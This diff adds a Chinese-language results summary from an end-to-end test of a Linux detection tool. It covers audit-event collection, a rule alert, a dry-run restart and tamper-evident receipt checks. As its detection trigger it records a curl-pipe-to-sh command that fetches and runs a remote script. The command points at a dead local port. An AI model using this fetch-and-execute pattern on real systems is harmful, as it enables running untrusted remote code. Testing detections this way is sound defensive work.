@@ -1,0 +1,100 @@
+# Linux E2E 真机验证 summary
+# 由 tools/e2e_linux.sh v1.0 生成；数字均为本次真机实测，不是模拟。
+
+run_start          = 2026-11-07T11:59:31+08:00
+hostname           = iZbp1f6lvwq2ousunwqpmdZ
+kernel             = 5.15.0-164-generic
+arch               = x86_64
+os                 = Ubuntu 22.04.5 LTS
+src_dir            = /tmp/aegis
+out_dir            = /tmp/aegis-e2e-out
+audit_log          = /var/log/audit/audit.log
+audit_key          = aegis_e2e
+rule_syscall       = execveat（避开 soak 的 execve，见文件头说明）
+unit               = aegis-e2e.service
+trigger_cmd        = curl -s --connect-timeout 1 --max-time 1 http://127.0.0.1:1/x.sh | sh
+auditd_before      = active
+audit_enabled      = 1
+auditctl_version   = auditctl version 3.0.7
+soak_pid           = 123808
+soak_alive_before  = 1
+soak_key_rules_before = 1
+e2e_key_rules_before  = 0
+
+trigger_start      = 2026-11-07T11:59:32+08:00
+trigger_rc         = 0
+sample_since       = 11/07/2026 11:59:31
+
+# ---- 1. 采集（LinuxAdapter().collect 解析真实 ausearch 输出）----
+sample_file        = /tmp/aegis-e2e-out/sample-events.log
+sample_lines       = 15
+events             = 2
+event_types        = {"network_connect": 1, "process_create": 1}
+trigger_events     = 1
+trigger_syscalls   = 322
+auditctl_self_ev   = 1
+adapter_last_error = (empty)
+
+# ---- 2. 规则（core.rules.evaluate_all）----
+alerts             = 1
+alert_rules        = {"R3": 1}
+R3_total           = 1
+R3_trigger_hit     = 1
+R3_trigger_cmdline = /bin/sh -c 'curl -s --connect-timeout 1 --max-time 1 http://127.0.0.1:1/x.sh | sh'
+
+# ---- 3. 干跑动作（LinuxAdapter().act，未执行）----
+action             = restart_service
+dry_run            = True
+commands           = ["systemctl restart aegis-e2e.service"]
+state_before       = inactive
+state_after        = inactive
+state_unchanged    = True
+note               = 干跑：未执行任何命令；systemctl 需要 root，请由运维确认后手动执行。
+
+# ---- 4. AI-CAP 回执 + 哈希链 ----
+receipt_file       = /tmp/aegis-e2e-out/receipts.jsonl
+receipt_hash       = sha256:f5c2a2c16b26035331280f7872874630e2732d397ad941a620fc939d314fa7c5
+receipt_prev_hash  = sha256:0000000000000000000000000000000000000000000000000000000000000000
+chain_ok           = True
+chain_total        = 1
+chain_failures     = []
+
+# ---- 5. 防篡改负向验证（复制一份，改 outcome/evidence）----
+tampered_file      = /tmp/aegis-e2e-out/receipts.tampered.jsonl
+tamper_detected    = True
+tamper_failures    = 1
+tamper_reasons     = ["hash mismatch"]
+
+# ---- 断言明细 ----
+PASS event_count_gt_0         2
+PASS R3_alert_present         1
+PASS R3_trigger_cmdline       /bin/sh -c 'curl -s --connect-timeout 1 --max-time 1 http://127.0.0.1:1/x.sh | sh'
+PASS trigger_process_create   1
+PASS trigger_syscall_322      syscalls=322
+PASS adapter_no_error         
+PASS dry_run_true             True
+PASS commands_non_empty       ['systemctl restart aegis-e2e.service']
+PASS state_unchanged          inactive -> inactive
+PASS state_inactive           inactive -> inactive
+PASS receipt_chain_ok         {'ok': True, 'total': 1, 'failures': []}
+PASS receipt_prev_hash_link   sha256:0000000000000000000000000000000000000000000000000000000000000000 (expected sha256:0000000000000000000000000000000000000000000000000000000000000000)
+PASS tamper_detected          {'ok': False, 'total': 1, 'failures': [{'index': 1, 'reason': 'hash mismatch', 'expected': 'sha256:f5c2a2c16b26035331280f7872874630e2732d397ad941a620fc939d314fa7c5', 'calculated': 'sha256:12c21b3cbfebcc094edc3e2fd6ce2b44cad81f1aead14acf9c00cbf273fa9b08'}]}
+
+# ---- 6. 清理与旁路影响 ----
+run_end                = 2026-11-07T11:59:36+08:00
+e2e_key_rules_after    = 0
+soak_key_rules_after   = 1
+soak_pid_after         = 123808
+soak_alive_after       = 1
+auditd_after           = active
+unit_file_exists_after = no
+unit_listed_after      = no
+python_rc              = 0
+state_before(bash)     = inactive
+state_after(bash)      = inactive
+cleanup_method         = auditctl -d 精确删除 -S execveat -k aegis_e2e（未使用 -D）
+
+# ---- 7. 结论 ----
+VERDICT                = PASS
+exit_code              = 0
+说明：采集/规则/干跑/回执/链校验/篡改检测/清理 全部通过。
